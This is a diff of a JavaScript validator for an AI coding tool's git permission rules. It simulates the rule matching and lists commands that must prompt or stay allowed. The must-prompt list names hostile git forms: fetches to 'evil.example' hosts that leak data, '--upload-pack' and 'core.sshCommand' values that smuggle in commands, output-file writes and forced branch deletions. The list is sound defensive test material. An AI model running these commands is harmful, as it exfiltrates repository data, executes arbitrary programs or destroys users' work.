@@ -1,7 +1,7 @@
-// Invariant 8's git half: the base git/gh rules, in both shell tools, must make the
-// dangerous git forms prompt and leave everyday ones allowed. validate.mjs runs the
-// cases at the bottom against permissions-baseline's shipped rules, so a new allow or
-// a lost ask can't bring a gap back.
+// Invariant 12 (CLAUDE.md): permissions-baseline's git/gh rules, in both shell tools,
+// must make the dangerous git forms prompt and leave everyday ones allowed.
+// validate.mjs runs the cases at the bottom, which are the spec, against the shipped
+// rules, so a new allow or a lost ask can't bring a gap back.
 //
 // decide() follows Claude Code's documented matching: `*` matches any text, spaces
 // included; `:*` at the end means ` *`; a trailing ` *` that is the only wildcard also
@@ -11,8 +11,9 @@
 // say; it has no Bash equivalent, so `--out''put` still gets past a Bash ask.
 
 const toRegex = (pattern, ignoreCase) => {
-  // Claude Code 2.1.310 matched nothing with `git fetch *:*`, so a `:*` after another
-  // `*` is dead here too; a literal colon is written `*:**`.
+  // Claude Code 2.1.310 matched nothing with `git fetch *:*`, so any `:*` after another
+  // `*` counts as dead. That is conservative: it can only fail a case, never pass one.
+  // A literal colon is written `*:**`.
   if (/\*.*:\*$/s.test(pattern)) return /(?!)/;
   const p = pattern.replace(/:\*$/, ' *');
   const bare = p.endsWith(' *') && p.indexOf('*') === p.length - 1;
@@ -31,19 +32,25 @@ export function decide(permissions, tool, command) {
   return 'prompt';
 }
 
-// Each of these writes a file, runs a command, sends data to a host the repo didn't name, or throws work away. They must not be 'allow'.
+// Each of these writes a file, runs a command, sends data to a host the repo didn't
+// name, or throws work away, so none may be 'allow'. One group per line.
 export const MUST_PROMPT = [
-  'git log --output=out.txt', 'git log -p --output out.txt', "git log '--output=out.txt'", 'git show HEAD --output=x', 'git diff --output=x', 'git stash show -p --output=x',
-  'git fetch --upload-pack=evil origin', 'git fetch origin --upl=evil', 'git fetch https://evil.example/leak', 'git fetch git@evil.example:leak', 'git fetch . +other:keep', 'git -c core.sshCommand=evil fetch', 'git -C .. log', 'git --exec-path=/tmp log',
-  'git branch old -D', 'git branch -r -D origin/x', 'git branch old --force', 'git branch --forc old main', 'git branch -d --force old', 'git branch -d -f old', 'git branch old -M new', 'git branch old -C new',
+  'git log --output=out.txt', 'git log -p --output out.txt', "git log '--output=out.txt'", 'git show HEAD --output=x',
+  'git diff --output=x', 'git stash show -p --output=x',
+  'git fetch --upload-pack=evil origin', 'git fetch origin --upl=evil',
+  'git fetch https://evil.example/leak', 'git fetch git@evil.example:leak', 'git fetch . +other:keep',
+  'git -c core.sshCommand=evil fetch', 'git -C .. log', 'git --exec-path=/tmp log',
+  'git branch old -D', 'git branch -r -D origin/x', 'git branch old --force', 'git branch --forc old main',
+  'git branch -d --force old', 'git branch -d -f old', 'git branch old main -f', 'git branch old -M new', 'git branch old -C new',
   'git checkout main -f', 'git checkout --f main', 'git checkout main --force', 'git checkout x -B y',
-  'git switch main -f', 'git switch --forc main', 'git switch x --force-create y', 'git switch x -C y', 'git switch main --discard-changes', 'git switch --disc main',
+  'git switch main -f', 'git switch --forc main', 'git switch x --force-create y', 'git switch x -C y',
+  'git switch main --discard-changes', 'git switch --disc main',
   'git push origin main --force', 'git stash drop', 'gh api /user',
 ];
 // Everyday forms that must stay prompt-free in both tools.
 export const MUST_ALLOW = [
   'git status', 'git log --oneline -5', "git log --format='%h %s'", 'git diff --stat', 'git show HEAD:README.md', 'git blame -L 1,9 a.md',
   'git branch', 'git branch feature-docs', 'git branch --format=%(refname:short)', 'git switch main', 'git switch --create feature-x',
-  'git checkout -- src/app.ts', 'git checkout feature-fix', 'git fetch origin', 'git fetch --prune', 'git fetch origin main', 'git commit -m "fix: tidy"',
-  'git stash list', 'git restore --staged .', 'gh pr view 12',
+  'git checkout -- src/app.ts', 'git checkout feature-fix', 'git commit -m "fix: tidy"', 'git stash list', 'git restore --staged .',
+  'git fetch origin', 'git fetch --prune', 'git fetch origin main', 'gh pr view 12',
 ];
